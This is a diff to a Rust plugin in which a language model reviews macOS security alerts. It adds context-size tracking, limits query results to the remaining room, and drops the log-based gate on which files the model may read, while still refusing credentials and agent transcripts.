@@ -13,15 +13,11 @@
 //!   would. The SQL is written by a model that has just read whatever an
 //!   attacker put in a command line, and `lake.query` lets a statement read
 //!   the view and nothing else.
-//! - `read_file` reads a file on this Mac as it is now, when the log gives a
-//!   reason to: it was run, as a script or as a program that is no part of
-//!   macOS, or the pack keeps it as an agent's
-//!   settings, instructions, MCP servers or extensions or as something that
-//!   runs later. What steers an agent or runs later does its work through
-//!   what it says, which the log does not hold. A file the pack keeps as
-//!   credentials or as an agent's transcripts is refused by its path (the
-//!   pack's own rules, ../../src/paths.rs), whatever the log says of it, and
-//!   so is a link to one, or to a file the log gives no reason to read. The tool is offered when the
+//! - `read_file` reads a file on this Mac as it is now: what a script, a
+//!   package or a settings file does is in what it says, which the log does
+//!   not hold. A file the pack keeps as credentials or as an agent's
+//!   transcripts is refused by its path (the pack's own rules,
+//!   ../../src/paths.rs), and so is a link to one. The tool is offered when the
 //!   plugin's config sets `files: true`, and its `data` is the directory the
 //!   log's paths are under (`/`), which the plugin reads at `/data`; what is
 //!   read goes to the model.
@@ -65,8 +61,15 @@ struct Component;
 
 export!(Component);
 
-/// Characters of one query's result the model is shown.
+/// Characters of one query's result the model is shown, at the most: less
+/// when the review has less room left ([`Room`]).
 const RESULT_LIMIT: usize = 12_000;
+/// Tokens of the model's context a review keeps clear for its answer: a
+/// report, or the next question.
+const REPLY_TOKENS: u64 = 2_000;
+/// How long a context size learned from a refusal is kept: a day, so a
+/// server started again with more is not held to less for long.
+const CONTEXT_TTL_MS: u64 = 24 * 60 * 60 * 1000;
 /// Rows of one query's result, and characters of one cell: a record whole
 /// or a long command line is cut there, and the `query` tool says so.
 /// The most of a result or a file a step keeps for whoever reads the review.
@@ -133,6 +136,9 @@ const COLUMNS: &[(&str, &str, &str)] = &[
     ("cwd", "exec['cwd']", "`exec`: the working directory"),
     ("env", "json_get_json(record, 'exec', 'env')",
      "`exec`: the few environment variables kept, those that steer a program, as JSON text; the rest are never stored"),
+    ("secret_env", "json_get_json(record, 'exec', 'secret_env')",
+     "`exec`: the names of the environment variables the program was started with that hold a key, a token or a \
+      password, a JSON list; null when none; a value is never stored"),
     ("file", "file", "file events: the file, its path in full where the alert writes a home as `~`"),
     ("renamed_from", "\"from\"", "`rename`: the name it had"),
     ("access", "access", "`open`: `read` or `write`"),
@@ -169,7 +175,7 @@ fn all_tools() -> Value {
         {
             "name": "query",
             "description": "Run one SQL statement (Apache DataFusion's SQL) on the `records` table and get the result as a \
-                            table. A result over 12,000 characters is an error and none of it is shown, and a cell over 2000 characters is cut (read on into one with `substr`), \
+                            table. A result over 12,000 characters, or over the room this review has left, is an error that shows none of it and says how many rows it has and which columns are largest, and a cell over 2000 characters is cut (read on into one with `substr`), \
                             so select the columns you need and filter, group or limit. \
                             A list is indexed from 1 (`args[1]`), tested with `array_has(args, 'x')`, and does not cast \
                             to text: use `array_to_string`. Write a time whole, `'2026-03-02T10:05:00Z'`, and name \
@@ -180,11 +186,10 @@ fn all_tools() -> Value {
         {
             "name": "read_file",
             "description": "Read a file on this Mac as it is now, which may not be as it was at the event: its size, when it \
-                            last changed, and its text. Only a file the log gives a reason to read: one that was run (a script, or a program that is \
-                            no part of macOS, of which you get the text found in it), or \
-                            one the pack keeps as an agent's settings, instructions, MCP servers or extensions, or as \
-                            something that runs later (a login item, a hook, a shell's rc file, a git config). Credentials \
-                            and an agent's transcripts are refused.",
+                            last changed, and its text (of a program, the text found in it). Any file the log names or \
+                            that would decide the alert: a script or program that ran, a package's code, a file that was written, \
+                            an agent's settings or instructions, something that runs later. Credentials \
+                            and an agent's transcripts are not read.",
             "parameters": {"type": "object", "properties": {"path": {"type": "string"}}, "required": ["path"]},
         },
         {
@@ -308,22 +313,95 @@ fn checked(answer: &Value) -> Option<&'static str> {
 }
 
 /// A query's result as the model is shown it, and whether it is one: a result
-/// over [`RESULT_LIMIT`] is not shown in part, the query is an error that says
-/// how to ask for less.
-fn shown(text: String) -> (String, bool) {
+/// over [`RESULT_LIMIT`], or over the `share` of the review's room a result
+/// may take (in tokens, where the model's context size is known), is not
+/// shown in part, the query is an error that says what of it is large
+/// ([`large`]) and how to ask for less.
+fn shown(text: String, share: Option<u64>) -> (String, bool) {
     if text.trim().is_empty() {
         return ("(no rows)".into(), true);
     }
     let total = text.chars().count();
-    if total > RESULT_LIMIT {
+    let most = RESULT_LIMIT.min(most(&text, total, share));
+    if total > most {
         return (
             format!(
-                "error: the result is {total} characters and the most shown is {RESULT_LIMIT}, so none of it is shown. Ask again for less: only the columns you need, fewer rows (a narrower WHERE, a LIMIT), or a count"
+                "error: the result is {total} characters and the most shown is {most}, so none of it is shown. {}Ask again for less: only the columns you need, a part of a long one (`substr`), fewer rows (a narrower WHERE, a LIMIT), or a count",
+                large(&text)
             ),
             false,
         );
     }
     (text, true)
+}
+
+/// The cells of a table's line: what lies between its bars, the line's ends
+/// included. A bar inside a cell is written `\\|` and ends none.
+fn bars(line: &str) -> Vec<&str> {
+    let (mut cells, mut from, mut escaped) = (Vec::new(), 0, false);
+    for (i, c) in line.char_indices() {
+        if c == '|' && !escaped {
+            cells.push(&line[from..i]);
+            from = i + 1;
+        }
+        escaped = c == '\\';
+    }
+    cells.push(&line[from..]);
+    cells
+}
+
+/// What of a result's table is large, as a sentence for the error that
+/// shows none of it: how many rows it has (tangent's count of them, and how
+/// many were read where that is fewer), and the one or two columns with the
+/// most characters, so that the model knows whether to ask for fewer rows or
+/// for less of a column. Nothing when the text is no table.
+fn large(table: &str) -> String {
+    let mut lines = table.lines().filter(|line| line.starts_with("| "));
+    let Some(heading) = lines.next() else {
+        return String::new();
+    };
+    let mut columns: Vec<(&str, usize)> = bars(heading)
+        .iter()
+        .map(|name| (name.trim(), 0))
+        .collect();
+    let mut read = 0usize;
+    for line in lines {
+        read += 1;
+        for (column, cell) in columns.iter_mut().zip(bars(line)) {
+            column.1 += cell.trim().chars().count();
+        }
+    }
+    // tangent's last line: `(700 rows; the first 500 shown: ...)`
+    let rows = table
+        .lines()
+        .last()
+        .and_then(|line| line.strip_prefix('(')?.split(' ').next()?.parse().ok())
+        .filter(|rows| *rows > read)
+        .map_or_else(
+            || format!("{read} rows"),
+            |rows: usize| format!("{rows} rows, of which {read} were read"),
+        );
+    columns.retain(|(name, _)| !name.is_empty());
+    columns.sort_by_key(|(_, chars)| std::cmp::Reverse(*chars));
+    let largest = match columns[..] {
+        [] => return format!("It has {rows}. "),
+        [(name, chars)] => format!("`{name}` ({chars} characters)"),
+        [(name, chars), (next, fewer), ..] => {
+            format!("`{name}` ({chars} characters), then `{next}` ({fewer})")
+        }
+    };
+    format!("It has {rows}, and its largest column is {largest}. ")
+}
+
+/// The most characters of `text` (`total` of them) a `share` of tokens has
+/// room for: all of them, or where the text is more tokens than the share,
+/// the share at this text's characters to a token, to the hundred below.
+fn most(text: &str, total: usize, share: Option<u64>) -> usize {
+    let size = tokens(text);
+    match share {
+        Some(share) if size > share => (total as u64 * share / size) as usize / 100 * 100,
+        _ => total,
+    }
 }
 
 /// `text` cut at [`STEP_LIMIT`], for a step.
@@ -414,6 +492,89 @@ const ASKED: &str = "You have run this query already, and what it gave is above.
 /// than the model reads.
 const NO_ROOM: &str = "error: this result is not shown: with it, this review is longer than you can read. Call `report` with what you have.";
 
+/// About how many tokens a model reads `text` as, counted by what a
+/// character is: ASCII letters in a row, from one capital to the next, are a
+/// token for every four; a digit is one; a space is none, and any other ASCII
+/// character half of one; a character outside ASCII is two. Prose comes out
+/// somewhat over what a tokenizer counts and hex and digits as counted, which
+/// is the side to be wrong on.
+fn tokens(text: &str) -> u64 {
+    let word = |letters: u64| letters.div_ceil(4) * 4;
+    // in quarters of a token
+    let (mut quarters, mut letters, mut lower) = (0, 0, false);
+    for c in text.chars() {
+        if c.is_ascii_alphabetic() {
+            if lower && c.is_ascii_uppercase() {
+                quarters += word(letters);
+                letters = 0;
+            }
+            letters += 1;
+            lower = c.is_ascii_lowercase();
+            continue;
+        }
+        quarters += word(letters);
+        letters = 0;
+        quarters += match c {
+            '0'..='9' => 4,
+            ' ' => 0,
+            c if c.is_ascii() => 2,
+            _ => 8,
+        };
+    }
+    (quarters + word(letters)).div_ceil(4)
+}
+
+/// The size of the model's context, in tokens, where a refusal says it:
+/// llama.cpp's `"n_ctx":32768`, or OpenAI's "maximum context length is
+/// 32768 tokens". Nothing else tells this plugin the size: `model.chat`
+/// gives a turn's `usage` and no limit.
+fn context_size(error: &str) -> Option<u64> {
+    ["n_ctx\":", "n_ctx\\\":", "maximum context length is "]
+        .iter()
+        .find_map(|before| {
+            let rest = &error[error.find(before)? + before.len()..];
+            let digits: String = rest
+                .trim_start()
+                .chars()
+                .take_while(char::is_ascii_digit)
+                .collect();
+            digits.parse().ok().filter(|n| *n > 0)
+        })
+}
+
+/// How much of the model's context a review has filled, in tokens: what the
+/// model counted for the last turn (`usage`: the whole prompt, and what it
+/// wrote) and an estimate ([`tokens`]) of what has been added since.
+/// `context` is the size, where a refusal has told it ([`context_size`]).
+struct Room {
+    context: Option<u64>,
+    used: u64,
+}
+
+impl Room {
+    /// A turn was taken: `usage` is its count, and `said` what it added when
+    /// the reply carries no count.
+    fn turn(&mut self, usage: &Value, said: &Value) {
+        let n = |k: &str| usage.get(k).and_then(Value::as_u64).unwrap_or(0);
+        match n("input_tokens") {
+            0 => self.used += tokens(&said.to_string()),
+            read => self.used = read + n("output_tokens"),
+        }
+    }
+
+    /// Tokens left for results, the answer's ([`REPLY_TOKENS`]) kept clear;
+    /// None while the context's size is not known.
+    fn left(&self) -> Option<u64> {
+        Some(self.context?.saturating_sub(REPLY_TOKENS + self.used))
+    }
+
+    /// The most one result may take: half of what is left, so that no one
+    /// result ends the review and each later one has less.
+    fn share(&self) -> Option<u64> {
+        Some(self.left()? / 2)
+    }
+}
+
 /// Whether the model refused the conversation for its length: by the code
 /// OpenAI's API gives and servers that speak it repeat, or by the error
 /// type llama.cpp's server gives in its place.
@@ -447,11 +608,16 @@ fn withdraw(messages: &mut [Value]) -> bool {
 /// a second time, which is not run. Once they are spent only `report` is
 /// offered; and when the model refuses the conversation for its length, the
 /// results it was last given are withdrawn and it reports on the rest.
+/// `context` is the size of the model's context in tokens where it is known,
+/// and is set when a refusal tells it: with it, a result is held to a share
+/// of the room the review has left ([`Room`]).
+#[allow(clippy::too_many_arguments)]
 fn review(
     alert: &Value,
     held: &Value,
     max_queries: usize,
     alert_with_prompt: bool,
+    context: &mut Option<u64>,
     mut run_query: impl FnMut(&str) -> (String, bool),
     mut read: Option<&mut dyn FnMut(&str) -> (String, bool)>,
     mut converse: impl FnMut(&Value) -> Result<Value, String>,
@@ -481,6 +647,10 @@ fn review(
     let mut spent = 0;
     let mut nudged = 0;
     let mut withdrawn = false;
+    let mut room = Room {
+        context: *context,
+        used: tokens(&json!([messages, tools]).to_string()),
+    };
     while (took.calls as usize) < max_queries + 6 {
         let request = if spent >= max_queries {
             json!({"messages": messages, "tools": only_report})
@@ -489,18 +659,27 @@ fn review(
         };
         let reply = match converse(&request) {
             Ok(reply) => reply,
-            Err(e) if too_long(&e) && !withdrawn && withdraw(&mut messages) => {
-                withdrawn = true;
-                spent = max_queries;
-                if let Some(step) = steps.last_mut() {
-                    step["withdrawn"] = json!(true);
+            Err(e) => {
+                // a refusal that tells the context's size: the next review
+                // knows its room from the start
+                if let Some(size) = context_size(&e) {
+                    room.context = Some(size);
+                    *context = Some(size);
                 }
-                continue;
+                if too_long(&e) && !withdrawn && withdraw(&mut messages) {
+                    withdrawn = true;
+                    spent = max_queries;
+                    if let Some(step) = steps.last_mut() {
+                        step["withdrawn"] = json!(true);
+                    }
+                    continue;
+                }
+                return (json!({"error": e}), ran, took, steps);
             }
-            Err(e) => return (json!({"error": e}), ran, took, steps),
         };
         took.calls += 1;
         took.add(&reply["usage"]);
+        room.turn(&reply["usage"], &reply["message"]);
         if reply["message"].is_null() {
             return (
                 json!({"error": "the model gave an empty turn"}),
@@ -540,7 +719,10 @@ fn review(
                         (ASKED.to_string(), false)
                     } else {
                         ran.push(sql.to_string());
-                        let (text, ok) = run_query(sql);
+                        let (text, ok) = match run_query(sql) {
+                            (text, true) => shown(text, room.share()),
+                            failed => failed,
+                        };
                         took.failed_queries += u64::from(!ok);
                         (text, ok)
                     };
@@ -566,6 +748,7 @@ fn review(
                     false,
                 ),
             };
+            room.used += tokens(&text);
             results
                 .push(json!({"id": call["id"], "name": call["name"], "text": text, "error": !ok}));
         }
@@ -586,11 +769,6 @@ fn review(
         took,
         steps,
     )
-}
-
-/// A string as SQL writes one.
-fn literal(text: &str) -> String {
-    format!("'{}'", text.replace('\'', "''"))
 }
 
 /// A path without its `.` and `..`, as far as the text says.
@@ -660,8 +838,8 @@ fn real(root: &std::path::Path, path: &str) -> Option<String> {
     Some(if done.is_empty() { "/".into() } else { done })
 }
 
-/// Whether the pack keeps `path` as what is never read, however the log
-/// came to name it: credentials, and an agent's transcripts.
+/// Whether the pack keeps `path` as what is never read: credentials, and an
+/// agent's transcripts.
 fn held_back(path: &str) -> bool {
     matches!(paths::group(path), Some(Group::Credentials | Group::State))
 }
@@ -689,80 +867,6 @@ fn whole(path: &str, home: Option<&str>) -> String {
     }
 }
 
-/// Whether the log gives a reason to read `path`, and when it does not, why
-/// not: the pack keeps it as what steers an agent or runs later and the log
-/// has an event on it, or the log shows it run, as a script or as a program
-/// that is no part of macOS. `rows` is this
-/// plugin's own SQL on the view, each row a JSON object.
-fn permitted(
-    path: &str,
-    home: Option<&str>,
-    rows: &mut dyn FnMut(&str) -> Result<Vec<Value>, String>,
-) -> (bool, String) {
-    let spelled = spellings(path);
-    let steers =
-        paths::group(path).is_some_and(|g| !matches!(g, Group::Credentials | Group::State));
-    if steers {
-        let files: Vec<String> = spelled.iter().map(|p| literal(p)).collect();
-        let seen = rows(&format!(
-            "SELECT count(*) AS n FROM records WHERE file IN ({})",
-            files.join(", ")
-        ));
-        match seen {
-            Ok(rows) if rows.first().and_then(|r| r["n"].as_u64()) > Some(0) => {
-                return (true, String::new())
-            }
-            Ok(_) => {}
-            Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-        }
-    }
-    let base = path.rsplit('/').next().unwrap_or(path);
-    let ran = match rows(&format!(
-        "SELECT DISTINCT script FROM records WHERE event = 'exec' AND strpos(script, {}) > 0",
-        literal(base)
-    )) {
-        Ok(ran) => ran,
-        Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-    };
-    for row in ran {
-        // `python ~/tools/sync.py`: the interpreter, then the file
-        let script = row.get("script").and_then(Value::as_str).unwrap_or("");
-        let file = script.split_once(' ').map_or("", |(_, f)| f);
-        if file.starts_with(['/', '~']) && spelled.contains(&normal(&whole(file, home))) {
-            return (true, String::new());
-        }
-    }
-    // `/tmp/tool`: started itself, and no part of macOS
-    let ran = match rows(&format!(
-        "SELECT DISTINCT program, platform FROM records WHERE event = 'exec' AND strpos(program, {}) > 0",
-        literal(base)
-    )) {
-        Ok(ran) => ran,
-        Err(e) => return (false, format!("the log could not be asked about it: {e}")),
-    };
-    for row in ran {
-        let program = row.get("program").and_then(Value::as_str).unwrap_or("");
-        if spelled.contains(&normal(&whole(program, home))) {
-            if row.get("platform") == Some(&Value::Bool(true)) {
-                // said as it is: "no record of it run" of a program that
-                // ran is what a model takes for the file never having run
-                return (
-                    false,
-                    "the log shows this file was run; it is a part of macOS, and a program that is part of macOS is not read"
-                        .into(),
-                );
-            }
-            return (true, String::new());
-        }
-    }
-    (
-        false,
-        "the log has no record of this file being run, as a program or as a script, and no event on it as an \
-             agent's settings, instructions, MCP servers or extensions or as something that runs later"
-            .into(),
-    )
-}
-
 /// The runs of printable ASCII in `data`, four characters or more, a line
 /// each, as `strings` prints them: what a binary property list says of the
 /// program it starts is read so.
@@ -774,18 +878,11 @@ fn strings(data: &[u8]) -> String {
         .join("\n")
 }
 
-/// A file's text for the model, when it may be read: the text shown, and
-/// whether it was read. What the pack keeps as credentials or an agent's
-/// transcripts never is, nor a link to one; any other needs `permit`'s leave
-/// (a path's leave to be read, and why not), and a link its leave for where
-/// it leads too. `root` is the directory the log's paths are under, as this
-/// plugin sees it, and `home` what `~` stands for.
-fn read_file(
-    root: &std::path::Path,
-    home: Option<&str>,
-    path: &str,
-    permit: &mut dyn FnMut(&str) -> (bool, String),
-) -> (String, bool) {
+/// A file's text for the model: the text shown, and whether it was read.
+/// Any file is read but what the pack keeps as credentials or an agent's
+/// transcripts, and a link to one. `root` is the directory the log's paths
+/// are under, as this plugin sees it, and `home` what `~` stands for.
+fn read_file(root: &std::path::Path, home: Option<&str>, path: &str) -> (String, bool) {
     const KEPT: &str =
         "the pack keeps it as credentials or an agent's transcripts, which are not read";
     let path = whole(path.trim(), home);
@@ -813,7 +910,6 @@ fn read_file(
             false,
         );
     }
-    // the file as it is, before the log is asked about it
     let gone = |e: std::io::Error| {
         let why = format!(
             "not read: {} (the file as it is now; the log is of then)",
@@ -828,17 +924,6 @@ fn read_file(
     };
     if !meta.is_file() {
         return ("not read: not a regular file".into(), false);
-    }
-    let (mut ok, mut why) = permit(&path);
-    if ok && link {
-        // A link is read only when where it leads may be read too: a
-        // settings file that is a link to someone's notes is not.
-        let (leads, reason) = permit(&real);
-        ok = leads;
-        why = format!("it is a link to {real}, and {reason}");
-    }
-    if !ok {
-        return (format!("not read: {why}"), false);
     }
     let mut data = Vec::new();
     let read = std::fs::File::open(&seen).and_then(|f| {
@@ -974,21 +1059,8 @@ fn reviewed(alert: &Value) -> Value {
     let files = config::get("files").is_some_and(|v| v.trim() == "true");
     // what `~` stands for: the config's `home`, else the HOME tangent runs with
     let home = config::get("home").or_else(|| std::env::var("HOME").ok());
-    // this plugin's own questions of the log: every row, each value whole
-    let mut rows = |sql: &str| -> Result<Vec<Value>, String> {
-        Ok(ask(sql, true, 5000, u32::MAX)?
-            .lines()
-            .filter_map(|l| serde_json::from_str(l).ok())
-            .collect())
-    };
-    let mut read = |path: &str| {
-        read_file(
-            std::path::Path::new("/data"),
-            home.as_deref(),
-            path,
-            &mut |p| permitted(p, home.as_deref(), &mut rows),
-        )
-    };
+    let mut read =
+        |path: &str| read_file(std::path::Path::new("/data"), home.as_deref(), path);
     let read: Option<&mut dyn FnMut(&str) -> (String, bool)> =
         if files { Some(&mut read) } else { None };
     let trace = format!(
@@ -1002,6 +1074,13 @@ fn reviewed(alert: &Value) -> Value {
             .and_then(Value::as_str)
             .unwrap_or("")
     );
+    // the size of the node's context, where a refusal has told it
+    let size = format!("context:{node}");
+    let known = match state::get(&size) {
+        Ok(Some(Scalar::Int(n))) => u64::try_from(n).ok(),
+        _ => None,
+    };
+    let mut context = known;
     let (answer, ran, took, steps) = match &held {
         Err(e) => (
             json!({"error": format!("reading the lake: {e}")}),
@@ -1014,12 +1093,13 @@ fn reviewed(alert: &Value) -> Value {
             held,
             setting("queries", 20) as usize,
             config::get("alert_with_prompt").is_some_and(|v| v.trim() == "true"),
+            &mut context,
             |sql| {
                 if sql.trim().is_empty() {
                     return ("error: one SQL statement, please".to_string(), false);
                 }
                 match ask(sql, false, ROWS, CELL) {
-                    Ok(rows) => shown(rows),
+                    Ok(rows) => (rows, true),
                     Err(e) => (format!("error: {e}"), false),
                 }
             },
@@ -1034,6 +1114,9 @@ fn reviewed(alert: &Value) -> Value {
             },
         ),
     };
+    if let (Some(n), true) = (context, context != known) {
+        let _ = state::set(&size, &Scalar::Int(n as i64), Some(CONTEXT_TTL_MS));
+    }
     let early = held.is_ok_and(|held| held["whole"] != true);
     record(alert, &node, answer, &ran, &steps, &took, began, early)
 }
@@ -1275,6 +1358,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |sql| {
                 asked.push(sql.to_string());
                 ("| n |\n| 3 |".into(), true)
@@ -1315,6 +1399,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |sql| match sql {
                 "SELECT 1" => ("x".repeat(STEP_LIMIT + 7), true),
                 _ => ("error: no column nope".into(), false),
@@ -1361,6 +1446,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| ("(no rows)".into(), false),
             None,
             |request| {
@@ -1405,6 +1491,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             model(vec![vec![report("suspicious")], vec![report("unresolved")]]),
@@ -1427,6 +1514,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| ("| n |\n| 1 |".into(), true),
             None,
             |request| {
@@ -1450,6 +1538,7 @@ mod tests {
             &held(),
             1,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             model(vec![
@@ -1480,6 +1569,7 @@ mod tests {
             &held(),
             2,
             false,
+            &mut None,
             |_| {
                 run += 1;
                 ("ok".into(), true)
@@ -1513,6 +1603,7 @@ mod tests {
             &held(),
             3,
             false,
+            &mut None,
             |_| {
                 run += 1;
                 ("error: too much".into(), false)
@@ -1546,6 +1637,7 @@ mod tests {
             &held(),
             1,
             false,
+            &mut None,
             |_| ("ok".into(), true),
             None,
             |request| {
@@ -1571,6 +1663,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| ("a long result".into(), true),
             None,
             |request| {
@@ -1598,6 +1691,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             |_| Err(long.to_string()),
@@ -1612,6 +1706,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             model(vec![vec![], vec![report("benign")]]),
@@ -1622,6 +1717,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             model(vec![]),
@@ -1637,6 +1733,7 @@ mod tests {
             &held(),
             20,
             false,
+            &mut None,
             |_| unreachable!(),
             None,
             |_| Err("the model failed the turn: content filtered".to_string()),
@@ -1679,14 +1776,173 @@ mod tests {
     }
 
     #[test]
+    fn tokens_are_counted_by_what_a_character_is() {
+        assert_eq!(tokens("DerivedData"), 3);
+        assert_eq!(tokens("the quick brown fox"), 6);
+        assert_eq!(tokens("0123456789"), 10);
+        assert_eq!(tokens("a1b2"), 4);
+        assert_eq!(tokens("/usr/bin"), 3);
+        assert_eq!(tokens("é"), 2);
+        assert_eq!(tokens(""), 0);
+    }
+
+    #[test]
+    fn a_refusal_tells_the_context_size() {
+        let llama = r#"status 400 Bad Request: {"error":{"code":400,"message":"request (5000 tokens) exceeds the available context size (4096 tokens), try increasing it","type":"exceed_context_size_error","n_prompt_tokens":5000,"n_ctx":4096}}"#;
+        assert_eq!(context_size(llama), Some(4096));
+        // as it reads inside another JSON string
+        assert_eq!(context_size(&llama.replace('"', "\\\"")), Some(4096));
+        let openai = "This model's maximum context length is 8192 tokens. However, your messages resulted in 9000 tokens.";
+        assert_eq!(context_size(openai), Some(8192));
+        assert_eq!(context_size("status 500: n_ctx"), None);
+        assert_eq!(context_size("the model gave an empty turn"), None);
+    }
+
+    /// A result as tangent gives one: a heading, a row a line, the count.
+    fn table(rows: usize, cell: &str) -> String {
+        let mut text = "| n | v |\n|---|---|\n".to_string();
+        for n in 0..rows {
+            text.push_str(&format!("| {n} | {cell} |\n"));
+        }
+        text + &format!("({rows} rows)")
+    }
+
+    /// A model that asks `sqls` one turn each and then reports, and says each
+    /// turn's prompt was `read` tokens.
+    fn counting(
+        sqls: Vec<Vec<&'static str>>,
+        read: u64,
+    ) -> impl FnMut(&Value) -> Result<Value, String> {
+        let mut turns = model(
+            sqls.into_iter()
+                .map(|turn| turn.into_iter().map(|sql| ("query", json!({"sql": sql}))).collect())
+                .chain([vec![report("benign")]])
+                .collect(),
+        );
+        move |request| {
+            let mut reply = turns(request)?;
+            reply["usage"] = json!({"input_tokens": read, "output_tokens": 10});
+            Ok(reply)
+        }
+    }
+
+    #[test]
+    fn a_result_is_held_to_a_share_of_the_room_left() {
+        // 4,000 tokens of context, 1,500 read and 10 written: 490 are left
+        // beside the answer's, and a result may take half, 245
+        let results = |context: Option<u64>, sqls: Vec<Vec<&'static str>>| {
+            let (_, _, took, steps) = review(
+                &alert(),
+                &held(),
+                20,
+                false,
+                &mut context.clone(),
+                |sql| match sql {
+                    "SELECT short" => (table(1, "7"), true),
+                    _ => (table(40, &"7".repeat(20)), true),
+                },
+                None,
+                counting(sqls, 1500),
+            );
+            let texts: Vec<String> = steps
+                .iter()
+                .flat_map(|s| s["calls"].as_array().cloned().unwrap_or_default())
+                .filter_map(|c| c["result"].as_str().map(String::from))
+                .collect();
+            (texts, took.failed_queries)
+        };
+        let (texts, failed) =
+            results(Some(4000), vec![vec!["SELECT short"], vec!["SELECT long"]]);
+        assert_eq!(texts[0], "| n | v |\n|---|---|\n| 0 | 7 |\n(1 rows)");
+        // forty rows of 23 tokens
+        assert_eq!(
+            texts[1],
+            "error: the result is 1219 characters and the most shown is 300, so none of it is shown. It has 40 rows, and its largest column is `v` (800 characters), then `n` (70). Ask again for less: only the columns you need, a part of a long one (`substr`), fewer rows (a narrower WHERE, a LIMIT), or a count"
+        );
+        assert_eq!(failed, 1);
+        // the size not known: the same result is shown
+        let (texts, failed) = results(None, vec![vec!["SELECT long"]]);
+        assert_eq!((texts[0].as_str(), failed), (table(40, &"7".repeat(20)).as_str(), 0));
+        // two results of one turn: the second has what the first left
+        let (texts, failed) = results(Some(100_000), vec![vec!["SELECT a", "SELECT b"]]);
+        assert_eq!((texts.len(), failed), (2, 0));
+        let (texts, failed) = results(Some(5500), vec![vec!["SELECT a", "SELECT b"]]);
+        assert_eq!(texts[0], table(40, &"7".repeat(20)));
+        assert!(texts[1].starts_with("error: the result is 1219 characters and the most shown is "), "{}", texts[1]);
+        assert_eq!(failed, 1);
+    }
+
+    #[test]
+    fn a_review_learns_the_context_size_from_a_refusal() {
+        let refusal = r#"status 400 Bad Request: {"error":{"message":"This model's maximum context length is 4096 tokens.","code":"context_length_exceeded"}}"#;
+        let mut turns = counting(vec![vec!["SELECT 1"]], 100);
+        let mut n = 0;
+        let mut context = None;
+        let (answer, _, _, steps) = review(
+            &alert(),
+            &held(),
+            20,
+            false,
+            &mut context,
+            |_| ("a long result".into(), true),
+            None,
+            |request| {
+                n += 1;
+                if n == 2 {
+                    return Err(refusal.to_string());
+                }
+                turns(request)
+            },
+        );
+        assert_eq!(context, Some(4096));
+        assert_eq!(answer["verdict"], "benign");
+        assert_eq!(steps[0]["withdrawn"], true);
+        // a refusal that says no size leaves what was known
+        let mut context = Some(4096);
+        review(&alert(), &held(), 20, false, &mut context, |_| unreachable!(), None, |_| {
+            Err("status 500".to_string())
+        });
+        assert_eq!(context, Some(4096));
+    }
+
+    #[test]
     fn a_long_result_is_an_error_and_an_empty_one_says_so() {
-        let (long, ok) = shown("é".repeat(RESULT_LIMIT + 40));
+        let (long, ok) = shown("é".repeat(RESULT_LIMIT + 40), None);
         assert!(!ok);
         assert!(long.starts_with(&format!("error: the result is {} characters", RESULT_LIMIT + 40)), "{long}");
         assert!(!long.contains('é'));
-        assert_eq!(shown("é".repeat(RESULT_LIMIT)), ("é".repeat(RESULT_LIMIT), true));
-        assert_eq!(shown("  \n".into()), ("(no rows)".into(), true));
-        assert_eq!(shown("| n |".into()), ("| n |".into(), true));
+        assert_eq!(shown("é".repeat(RESULT_LIMIT), None), ("é".repeat(RESULT_LIMIT), true));
+        assert_eq!(shown("  \n".into(), None), ("(no rows)".into(), true));
+        assert_eq!(shown("| n |".into(), None), ("| n |".into(), true));
+    }
+
+    #[test]
+    fn the_error_for_a_long_result_says_its_rows_and_its_largest_columns() {
+        // three rows: a long command with a bar in it, and a short path
+        let command = format!("echo {} \\| wc", "a".repeat(RESULT_LIMIT / 3));
+        let table = format!(
+            "| pid | command | exe |\n|---|---|---|\n{}(3 rows)\n",
+            format!("| 7 | {command} | /bin/sh |\n").repeat(3)
+        );
+        let (text, ok) = shown(table.clone(), None);
+        assert!(!ok);
+        assert_eq!(
+            text,
+            format!(
+                "error: the result is {} characters and the most shown is {RESULT_LIMIT}, so none of it is shown. It has 3 rows, and its largest column is `command` ({} characters), then `exe` (21). Ask again for less: only the columns you need, a part of a long one (`substr`), fewer rows (a narrower WHERE, a LIMIT), or a count",
+                table.chars().count(),
+                3 * command.chars().count()
+            )
+        );
+        assert_eq!(bars("| a \\| b | c |"), ["", " a \\| b ", " c ", ""]);
+        // one column, and more rows than tangent read: its count is the one told
+        let rows = "| 1 |\n".repeat(4);
+        assert_eq!(
+            large(&format!("| n |\n|---|\n{rows}(900 rows; the first 4 shown: filter, group or LIMIT)\n")),
+            "It has 900 rows, of which 4 were read, and its largest column is `n` (4 characters). "
+        );
+        // what is no table has nothing said of it
+        assert_eq!(large("no table"), "");
     }
 
     /// A directory that stands for `/`, with these files under it; removed
@@ -1712,11 +1968,8 @@ mod tests {
             std::os::unix::fs::symlink(to, at).unwrap();
         }
 
-        /// `read_file` with a log that gives a reason for these paths.
-        fn read(&self, path: &str, reasons: &[&str]) -> (String, bool) {
-            read_file(&self.0, Some("/Users/dev"), path, &mut |p| {
-                (reasons.contains(&p), "the log gives no reason".to_string())
-            })
+        fn read(&self, path: &str) -> (String, bool) {
+            read_file(&self.0, Some("/Users/dev"), path)
         }
     }
 
@@ -1729,9 +1982,9 @@ mod tests {
     const SETTINGS: &str = "/Users/dev/.claude/settings.json";
 
     #[test]
-    fn a_permitted_file_is_its_size_its_time_and_its_text() {
+    fn a_file_is_its_size_its_time_and_its_text() {
         let root = Root::new("read", &[(SETTINGS, b"{\"hooks\": {}}")]);
-        let (text, ok) = root.read(SETTINGS, &[SETTINGS]);
+        let (text, ok) = root.read(SETTINGS);
         assert!(ok);
         assert!(
             text.starts_with("/Users/dev/.claude/settings.json: 13 bytes, last changed 20"),
